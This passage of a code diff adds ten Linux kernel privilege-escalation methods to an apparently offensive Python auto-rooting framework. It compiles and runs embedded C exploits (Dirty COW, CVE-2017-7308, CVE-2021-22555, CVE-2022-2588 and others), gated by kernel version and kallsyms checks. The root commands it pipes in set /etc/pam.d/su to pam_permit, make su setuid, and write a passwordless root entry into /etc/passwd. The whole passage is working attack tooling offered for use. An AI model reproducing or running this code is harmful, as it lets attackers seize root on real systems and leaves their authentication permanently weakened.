+      printf("256 freed done\n");
+
+      if (write(pipe_child[1], "OK", 2) != 2) {
+        err(1, "write to parent\n");
+      }
+      while (1) {
+        sleep(1000);
+      }
+    }
+  }
+}
+
+int main(int argc, char **argv) {
+  global = (char *)mmap(NULL, 0x2000, PROT_READ | PROT_WRITE | PROT_EXEC,
+                        MAP_SHARED | MAP_ANON, -1, 0);
+  memset(global, 0, 0x2000);
+
+  self_path = global;
+  snprintf(self_path, 0x100, "%s/%s", get_current_dir_name(), argv[0]);
+  printf("self path %s\n", self_path);
+
+  int fd = open(target, 0);
+  content = (char *)(global + 0x100);
+  strcpy(content, overwrite);
+  read(fd, content + strlen(overwrite), 0x1000);
+  close(fd);
+
+  assert(pipe(pipe_main) == 0);
+
+  printf("prepare done\n");
+
+  if (fork() == 0) {
+    run_exp();
+    while (1) {
+      sleep(10000);
+    }
+  }
+
+  char data;
+  read(pipe_main[0], &data, 1);
+  if (data == 0) {
+    printf("succeed\n");
+  } else {
+    printf("failed\n");
+  }
+}
+'''
+
+
+# --------------------------------------------------
+# PAKET CVE KERNEL LAMA (untuk kernel 3.10.0 / 4.x era lama).
+# Semua method punya gate berlapis agar TIDAK crash di kernel yang salah:
+#   1) _vendor_patched()  - rpm/deb changelog + tabel versi (_CVE_FIX)
+#   2) gate build spesifik - prefix versi/distro, ATAU
+#   3) gate kallsyms       - alamat commit_creds harus PERSIS sama dengan
+#      yang di-hardcode exploit (artinya build kernel = build asli exploit)
+#   4) self-detect bawaan exploit - langsung exit kalau kernel tak dikenal
+# Bukti root: shell hasil exploit membaca stdin -> tulis /tmp/.<tag>_proof
+# (berisi output `id` = uid=0(root) + penanda <TAG>_ROOT_OK).
+# --------------------------------------------------
+
+
+def _os_release_id():
+    """ID distro dari /etc/os-release ('' kalau tak terbaca)."""
+    try:
+        with open("/etc/os-release", "r") as f:
+            for line in f:
+                if line.startswith("ID="):
+                    return line.split("=", 1)[1].strip().strip('"').strip("'").lower()
+    except OSError:
+        pass
+    return ""
+
+
+def _oldexp_kallsyms_addr(sym):
+    """Alamat symbol dari /proc/kallsyms; 0 kalau tak terbaca/di-zero-kan."""
+    try:
+        with open("/proc/kallsyms", "r") as f:
+            for line in f:
+                parts = line.split()
+                if len(parts) >= 3 and parts[2] == sym:
+                    return int(parts[0], 16)
+    except (OSError, ValueError):
+        pass
+    return 0
+
+
+def _oldexp_proof(tag):
+    try:
+        with open("/tmp/.%s_proof" % tag, "r") as f:
+            return f.read()
+    except OSError:
+        return ""
+
+
+def _oldexp_ok(tag):
+    """(bool, isi) - True kalau proof berisi uid=0(root) + <TAG>_ROOT_OK."""
+    p = _oldexp_proof(tag)
+    return ("uid=0(root)" in p and (tag.upper() + "_ROOT_OK") in p), p
+
+
+def _oldexp_run(tag, c_src, flags, libs=None, args=None, timeout=600,
+                pre_run=None):
+    """Tulis sumber C embedded -> compile -> jalankan.
+
+    stdin proses diberi perintah root (patch pam su + tulis proof).
+    Return (compiled, out): compiled=False -> compile gagal (out = log gcc).
+    """
+    libs = libs or []
+    args = args or []
+    rnd = "%08x" % (os.getpid() ^ int(time.time()))
+    c_path = "/tmp/.%s_%s.c" % (tag, rnd)
+    bin_path = "/tmp/.%s_%s.elf" % (tag, rnd)
+    proof = "/tmp/.%s_proof" % tag
+    _dirtywrap_cleanup(proof)
+    try:
+        with open(c_path, "w", encoding="utf-8") as f:
+            f.write(c_src)
+    except OSError as e:
+        return False, "tulis sumber: %s" % e
+    cc = shutil.which("gcc") or shutil.which("cc")
+    if not cc:
+        _dirtywrap_cleanup(c_path)
+        return False, "gcc tidak ada"
+    try:
+        p = subprocess.run([cc] + list(flags) + ["-o", bin_path, c_path] + list(libs),
+                           stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                           timeout=180)
+    except (OSError, subprocess.TimeoutExpired) as e:
+        _dirtywrap_cleanup(c_path, bin_path)
+        return False, "gcc: %s" % e
+    out = (p.stdout or b"").decode(errors="replace")
+    if p.returncode != 0 or not os.path.exists(bin_path):
+        _dirtywrap_cleanup(c_path, bin_path)
+        return False, out
+    root_cmd = ("sed -i 's/pam_rootok\\.so/pam_permit.so/' /etc/pam.d/su 2>/dev/null; "
+                "chmod 4755 /usr/bin/su /bin/su 2>/dev/null; "
+                "id > %s 2>&1; echo %s_ROOT_OK >> %s; exit"
+                % (proof, tag.upper(), proof))
+    cmd = list(pre_run or []) + [bin_path] + list(args)
+    try:
+        p2 = subprocess.Popen(cmd, stdin=subprocess.PIPE,
+                              stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                              cwd="/tmp", start_new_session=True)
+        try:
+            o2, _ = p2.communicate(root_cmd.encode(), timeout=timeout)
+        except subprocess.TimeoutExpired:
+            # bunuh SELURUH grup proses (exploit suka fork anak) — bukan
+            # hanya proses induknya, agar tak ada sisa race/keyctl loop.
+            try:
+                os.killpg(os.getpgid(p2.pid), signal.SIGKILL)
+            except OSError:
+                p2.kill()
+            try:
+                o2, _ = p2.communicate(timeout=10)
+            except Exception:
+                o2 = b""
+            out += "\n[timeout %ds - proses dibunuh]" % timeout
+        out += (o2 or b"").decode(errors="replace")
+    except OSError as e:
+        out += "\nrun: %s" % e
+    _dirtywrap_cleanup(c_path, bin_path)
+    return True, out
+
+
+def _oldexp_show(out, n=14):
+    for line in out.splitlines()[-n:]:
+        log("    %s" % line)
+
+
+def _oldexp_backup_passwd(tag):
+    """Backup /etc/passwd sebelum dimodifikasi (aturan: destruktif = backup dulu)."""
+    for bak in ("/dev/shm/.%s_passwd.bak" % tag, "/tmp/.%s_passwd.bak" % tag):
+        try:
+            with open("/etc/passwd", "rb") as src, open(bak, "wb") as dst:
+                dst.write(src.read())
+            log("[*] backup /etc/passwd -> %s" % bak)
+            return bak
+        except OSError:
+            continue
+    log("[!] backup /etc/passwd gagal - lanjut tanpa backup")
+    return ""
+
+
+def _oldexp_arch_ok(tag):
+    if os.uname().machine not in ("x86_64", "amd64"):
+        log("[-] %s: x86_64 only - dilewati" % tag)
+        return False
+    return True
+
+
+# --------------------------------------------------
+# METHOD 57: Dirty COW - CVE-2016-5195
+#   Race madvise(MADV_DONTNEED) vs write /proc/self/mem pada MAP_PRIVATE
+#   mapping file read-only -> tulis "root::0:0:..." di offset 0 /etc/passwd.
+#   Tanpa offset kernel, tanpa syarat config -> aman di kernel mana pun
+#   yang belum di-patch (race kalah = tulis gagal, tanpa crash).
+#   Sumber: dirtycow.github.io (dirtyc0w.c). Gate: _vendor_patched saja.
+# --------------------------------------------------
+
+def try_cve_2016_5195():
+    log("\n[=== METHOD 57: Dirty COW (CVE-2016-5195) - COW write /etc/passwd ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if _vendor_patched("CVE-2016-5195"):
+        log("[-] kernel %s sudah memuat fix CVE-2016-5195 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    _oldexp_backup_passwd("m57")
+    log("[*] jalankan dirtyc0w (race, bisa beberapa menit) ...")
+    ok, out = _oldexp_run("m57", CVE_2016_5195_DIRTYCOW_C,
+                          ["-O2", "-pthread", "-lm", "-w"],
+                          args=["/etc/passwd", "root::0:0:root:/root:/bin/bash\n"],
+                          timeout=600)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out, 6)
+    if _check_passwd_patched():
+        log("[+++] CVE-2016-5195 sukses - bukti: baris-1 /etc/passwd = root::0:0:")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2016-5195 gagal (passwd tak berubah - race tak menang / kernel sudah fix)")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 58: CVE-2017-7308 (AF_PACKET packet_set_ring heap OOB)
+#   Self-detect kernels[] bawaan -> exit kalau bukan build yang dikenal.
+#   Build-specific: Ubuntu 16.04 4.8.0-34..45 (generic/lowlatency).
+#   Sumber: bcoles/kernel-exploits (updated xairy). Butuh userns.
+# --------------------------------------------------
+
+def try_cve_2017_7308():
+    log("\n[=== METHOD 58: CVE-2017-7308 (AF_PACKET packet_set_ring OOB) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M58"):
+        return False
+    if _vendor_patched("CVE-2017-7308"):
+        log("[-] kernel %s sudah memuat fix CVE-2017-7308 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    rel = os.uname().release
+    if _os_release_id() != "ubuntu" or not rel.startswith("4.8.0-"):
+        log("[-] exploit build-specific: butuh Ubuntu 16.04 4.8.0-34..45-generic/lowlatency (got %s) - dilewati" % rel)
+        return False
+    st, det = userns_status()
+    if st != "ok":
+        log("[-] butuh unpriv user namespace (status: %s %s) - dilewati" % (st, det))
+        return False
+    ok, out = _oldexp_run("m58", CVE_2017_7308_C,
+                          ["-O2", "-pthread", "-lm", "-w"], timeout=600)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m58")
+    if good:
+        log("[+++] CVE-2017-7308 sukses - bukti uid=0(root) di /tmp/.m58_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2017-7308 gagal")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 59: CVE-2016-8655 (AF_PACKET packet_set_ring race)
+#   Self-detect kernels[] bawaan. Build-specific: Ubuntu 14.04/16.04
+#   4.4.0-21..53.74 (generic/lowlatency, -14.04.1 variants).
+#   Sumber: bcoles/kernel-exploits chocobo_root.c. Butuh userns.
+# --------------------------------------------------
+
+def try_cve_2016_8655():
+    log("\n[=== METHOD 59: CVE-2016-8655 (AF_PACKET race - chocobo_root) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M59"):
+        return False
+    if _vendor_patched("CVE-2016-8655"):
+        log("[-] kernel %s sudah memuat fix CVE-2016-8655 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    rel = os.uname().release
+    if _os_release_id() != "ubuntu" or not rel.startswith("4.4.0-"):
+        log("[-] exploit build-specific: butuh Ubuntu 14.04/16.04 4.4.0-21..53.74 (got %s) - dilewati" % rel)
+        return False
+    st, det = userns_status()
+    if st != "ok":
+        log("[-] butuh unpriv user namespace (status: %s %s) - dilewati" % (st, det))
+        return False
+    ok, out = _oldexp_run("m59", CVE_2016_8655_C,
+                          ["-O2", "-pthread", "-lm", "-w"], timeout=600)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m59")
+    if good:
+        log("[+++] CVE-2016-8655 sukses - bukti uid=0(root) di /tmp/.m59_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2016-8655 gagal")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 60: CVE-2017-1000112 (UFO non-UFO switch OOB write)
+#   Self-detect distro+kernel bawaan. Build-specific: Ubuntu/Mint/Zorin
+#   4.4.0-21..89 dan 4.8.0-34..58. Sumber: bcoles (updated xairy).
+#   Butuh userns.
+# --------------------------------------------------
+
+def try_cve_2017_1000112():
+    log("\n[=== METHOD 60: CVE-2017-1000112 (UFO OOB write) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M60"):
+        return False
+    if _vendor_patched("CVE-2017-1000112"):
+        log("[-] kernel %s sudah memuat fix CVE-2017-1000112 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    rel = os.uname().release
+    did = _os_release_id()
+    if did not in ("ubuntu", "linuxmint", "zorin") or \
+            not (rel.startswith("4.4.0-") or rel.startswith("4.8.0-")):
+        log("[-] exploit build-specific: butuh Ubuntu/Mint/Zorin 4.4.0-21..89 / 4.8.0-34..58 (got %s) - dilewati" % rel)
+        return False
+    st, det = userns_status()
+    if st != "ok":
+        log("[-] butuh unpriv user namespace (status: %s %s) - dilewati" % (st, det))
+        return False
+    ok, out = _oldexp_run("m60", CVE_2017_1000112_C,
+                          ["-O2", "-pthread", "-lm", "-w"], timeout=600)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m60")
+    if good:
+        log("[+++] CVE-2017-1000112 sukses - bukti uid=0(root) di /tmp/.m60_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2017-1000112 gagal")
+    return False
+
+# --------------------------------------------------
+# METHOD 61: CVE-2021-22555 (netfilter xt_compat heap OOB)
+#   Self-detect kernels[] bawaan (Ubuntu 5.8.0-23..48 + COS 5.4).
+#   Compile butuh gcc-multilib (-m32 -static). Bug ada sejak 2.6.19,
+#   exploit ini hanya untuk build yang ada di tabelnya.
+#   Sumber: bcoles (updated theflow). Butuh userns + ip_tables.
+# --------------------------------------------------
+
+def try_cve_2021_22555():
+    log("\n[=== METHOD 61: CVE-2021-22555 (netfilter xt_compat OOB) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M61"):
+        return False
+    if _vendor_patched("CVE-2021-22555"):
+        log("[-] kernel %s sudah memuat fix CVE-2021-22555 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    rel = os.uname().release
+    if _os_release_id() != "ubuntu" or not rel.startswith("5.8.0-"):
+        log("[-] exploit build-specific: butuh Ubuntu 20.04 5.8.0-23..48-generic (got %s) - dilewati" % rel)
+        return False
+    st, det = userns_status()
+    if st != "ok":
+        log("[-] butuh unpriv user namespace (status: %s %s) - dilewati" % (st, det))
+        return False
+    ok, out = _oldexp_run("m61", CVE_2021_22555_C,
+                          ["-m32", "-static", "-O2", "-pthread", "-lm", "-w"],
+                          timeout=600)
+    if not ok:
+        log("[-] compile gagal (butuh gcc-multilib/32-bit?) : %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m61")
+    if good:
+        log("[+++] CVE-2021-22555 sukses - bukti uid=0(root) di /tmp/.m61_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2021-22555 gagal")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 62: CVE-2016-0728 (keyring refcount overflow UAF - Perception Point)
+#   Gate KUNCI: /proc/kallsyms commit_creds harus PERSIS
+#   0xffffffff81094250 (alamat hardcode exploit) -> hanya jalan di build
+#   kernel asli exploit (KASLR off / vmlinux sama). Kalau kptr_restrict
+#   atau build beda -> skip (aman). Loop incref ~4.3e9 keyctl (bisa >1 jam).
+#   Sumber: SecWiki/linux-kernel-exploits (EDB). Link: -l:libkeyutils.so.1
+#   (fallback -lkeyutils / polos), keyutils.h sudah di-inline.
+# --------------------------------------------------
+
+def try_cve_2016_0728():
+    log("\n[=== METHOD 62: CVE-2016-0728 (keyring refcount UAF) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M62"):
+        return False
+    if _vendor_patched("CVE-2016-0728"):
+        log("[-] kernel %s sudah memuat fix CVE-2016-0728 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    want = 0xffffffff81094250
+    got = _oldexp_kallsyms_addr("commit_creds")
+    if got != want:
+        log("[-] build tak cocok: commit_creds=%s (butuh %s) - dilewati"
+            % (hex(got), hex(want)))
+        return False
+    log("[*] build cocok (commit_creds pas) - loop incref bisa >1 jam ...")
+    ok, out = False, ""
+    for libs in (["-l:libkeyutils.so.1"], ["-lkeyutils"], []):
+        ok, out = _oldexp_run("m62", CVE_2016_0728_C, ["-O2", "-w"],
+                              libs=libs, args=["smoky0728"], timeout=4500)
+        if ok:
+            break
+    if not ok:
+        log("[-] compile gagal (butuh libkeyutils?): %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m62")
+    if good:
+        log("[+++] CVE-2016-0728 sukses - bukti uid=0(root) di /tmp/.m62_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2016-0728 gagal")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 63: CVE-2017-11176 (mq_notify double sock_put UAF - LEXFO)
+#   Exploit memakai alamat absolut (commit_creds, gadget ROP, offset
+#   task_struct) -> gate: kallsyms commit_creds harus PERSIS
+#   0xffffffff810b8ee0 (build asli lexfo). Lain -> skip.
+#   Sumber: lexfo/cve-2017-11176.
+# --------------------------------------------------
+
+def try_cve_2017_11176():
+    log("\n[=== METHOD 63: CVE-2017-11176 (mq_notify UAF) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M63"):
+        return False
+    if _vendor_patched("CVE-2017-11176"):
+        log("[-] kernel %s sudah memuat fix CVE-2017-11176 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    want = 0xffffffff810b8ee0
+    got = _oldexp_kallsyms_addr("commit_creds")
+    if got != want:
+        log("[-] build tak cocok: commit_creds=%s (butuh %s) - dilewati"
+            % (hex(got), hex(want)))
+        return False
+    log("[*] build cocok (commit_creds pas) ...")
+    ok, out = _oldexp_run("m63", CVE_2017_11176_C,
+                          ["-O0", "-fPIC", "-std=gnu99", "-pthread", "-lm", "-w"],
+                          timeout=600)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m63")
+    if good:
+        log("[+++] CVE-2017-11176 sukses - bukti uid=0(root) di /tmp/.m63_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2017-11176 gagal")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 64: CVE-2017-6074 (DCCP double-free - xairy)
+#   Tanpa self-detect -> gate manual berlapis:
+#     release == 4.4.0-62-generic (build uji xairy)
+#     kallsyms commit_creds == 0xffffffff810a2840 (KASLR off / vmlinux sama)
+#     modul DCCP harus bisa dibuat socket-nya (autoload)
+#   Sumber: xairy/kernel-exploits CVE-2017-6074/poc.c.
+# --------------------------------------------------
+
+def try_cve_2017_6074():
+    log("\n[=== METHOD 64: CVE-2017-6074 (DCCP double-free) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M64"):
+        return False
+    if _vendor_patched("CVE-2017-6074"):
+        log("[-] kernel %s sudah memuat fix CVE-2017-6074 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    rel = os.uname().release
+    if not rel.startswith("4.4.0-62-generic"):
+        log("[-] exploit build-specific: butuh 4.4.0-62-generic (build uji xairy), got %s - dilewati" % rel)
+        return False
+    want = 0xffffffff810a2840
+    got = _oldexp_kallsyms_addr("commit_creds")
+    if got != want:
+        log("[-] build tak cocok: commit_creds=%s (butuh %s) - dilewati"
+            % (hex(got), hex(want)))
+        return False
+    try:
+        libc = ctypes.CDLL(None, use_errno=True)
+        fd = libc.socket(2, 6, 333)   # AF_INET, SOCK_DCCP, IPPROTO_DCCP
+        if fd < 0:
+            log("[-] modul DCCP tidak tersedia - dilewati")
+            return False
+        libc.close(fd)
+    except Exception as e:
+        log("[-] probe DCCP gagal (%s) - dilewati" % e)
+        return False
+    log("[*] build cocok + DCCP siap ...")
+    ok, out = _oldexp_run("m64", CVE_2017_6074_C,
+                          ["-O2", "-pthread", "-lm", "-w"], timeout=300)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m64")
+    if good:
+        log("[+++] CVE-2017-6074 sukses - bukti uid=0(root) di /tmp/.m64_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2017-6074 gagal")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 65: CVE-2016-9793 (SO_SNDBUFFORCE signedness - pengganti CVE-2017-2636)
+#   CATATAN: CVE-2017-2636 (n_hdlc) TIDAK dipakai - satu-satunya sumber
+#   publik yang ada punya placeholder <todo> (tak bisa compile) / kode
+#   riset 4.11-rc1. Sebagai gantinya: exploit bcoles/xairy yang self-detect
+#   (kernels[] + cek SMEP/SMAP -> exit sendiri kalau build tak dikenal).
+#   Gate wrapper: prefix versi 3.13/3.19/4.2/4.4.0- + userns.
+#   CAP_NET_ADMIN dipenuhi via unshare -Urn.
+# --------------------------------------------------
+
+def try_cve_2016_9793():
+    log("\n[=== METHOD 65: CVE-2016-9793 (SO_SNDBUFFORCE signedness) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M65"):
+        return False
+    if _vendor_patched("CVE-2016-9793"):
+        log("[-] kernel %s sudah memuat fix CVE-2016-9793 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    rel = os.uname().release
+    if not rel.startswith(("3.13.0-", "3.19.0-", "4.2.0-", "4.4.0-")):
+        log("[-] exploit target table: butuh kernel 3.13/3.19/4.2/4.4.0-21.. (got %s) - dilewati" % rel)
+        return False
+    unshare = shutil.which("unshare")
+    st, det = userns_status()
+    if not unshare or st != "ok":
+        log("[-] butuh userns (status: %s %s) - dilewati" % (st, det))
+        return False
+    ok, out = _oldexp_run("m65", CVE_2016_9793_C, ["-O2", "-w"],
+                          libs=["-lpthread", "-lm"], timeout=300,
+                          pre_run=[unshare, "-Urn"])
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m65")
+    if good:
+        log("[+++] CVE-2016-9793 sukses - bukti uid=0(root) di /tmp/.m65_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2016-9793 gagal")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 66: CVE-2022-2588 (cls_route UAF - DirtyCred tulis /etc/passwd)
+#   Data-only (tanpa alamat kernel). Bug ada di kernel 3.17..5.18 (fix 5.19);
+#   gate versi membuang 3.10 (belum kena bug) dan >=5.19 (sudah fix).
+#   Sumber: Markakd/CVE-2022-2588. Dimodif: string overwrite diganti jadi
+#   baris "root::0:0:root:/root:/bin/bash" (password root kosong) agar bisa
+#   langsung dipakai framework. Backup /etc/passwd dulu.
+#   Butuh unpriv user namespace (exploit unshare sendiri) + cls_route.
+# --------------------------------------------------
+
+def try_cve_2022_2588():
+    log("\n[=== METHOD 66: CVE-2022-2588 (cls_route UAF - DirtyCred passwd) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M66"):
+        return False
+    if _vendor_patched("CVE-2022-2588"):
+        log("[-] kernel %s sudah memuat fix CVE-2022-2588 (paket: %s) - dilewati"
+            % (os.uname().release, _kernel_pkg_info()[1] or "?"))
+        return False
+    rel = os.uname().release
+    try:
+        bits = rel.split(".")
+        kv = (int(bits[0]), int(bits[1]))
+    except (ValueError, IndexError):
+        log("[-] rilis kernel tak terbaca (%s) - dilewati" % rel)
+        return False
+    if kv < (3, 17) or kv >= (5, 19):
+        log("[-] exploit build-specific: butuh kernel 3.17..5.18 (bug tak ada di %s) - dilewati" % rel)
+        return False
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    st, det = userns_status()
+    if st != "ok":
+        log("[-] butuh unpriv user namespace (status: %s %s) - dilewati" % (st, det))
+        return False
+    _oldexp_backup_passwd("m66")
+    ok, out = _oldexp_run("m66", CVE_2022_2588_C,
+                          ["-O2", "-pthread", "-lm", "-w"], timeout=300)
+    if not ok:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    if "succeed" in out and _check_passwd_patched():
+        log("[+++] CVE-2022-2588 sukses - bukti: baris-1 /etc/passwd = root::0:0:")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2022-2588 gagal (output: %s)"
+        % ("succeed" if "succeed" in out else "failed/tak ada marker"))
+    return False
+
+
 def main():
     log("=" * 55)
     log("  SuperSmoky & Leviathan Perfect Hunter")
@@ -92472,6 +101094,16 @@ def main():
         ("M54", try_cve_2026_143204, True, False),
         ("M55", try_cve_2026_23060, True, False),
         ("M56", try_cve_2026_68121, True, False),
+        ("M57", try_cve_2016_5195, True, False),
+        ("M58", try_cve_2017_7308, True, False),
+        ("M59", try_cve_2016_8655, True, False),
+        ("M60", try_cve_2017_1000112, True, False),
+        ("M61", try_cve_2021_22555, True, False),
+        ("M62", try_cve_2016_0728, True, False),
+        ("M63", try_cve_2017_11176, True, False),
+        ("M64", try_cve_2017_6074, True, False),
+        ("M65", try_cve_2016_9793, True, False),
+        ("M66", try_cve_2022_2588, True, False),
     ]
     for name, fn, needs_suid, needs_cf in methods:
         if needs_suid and suid_blockers:
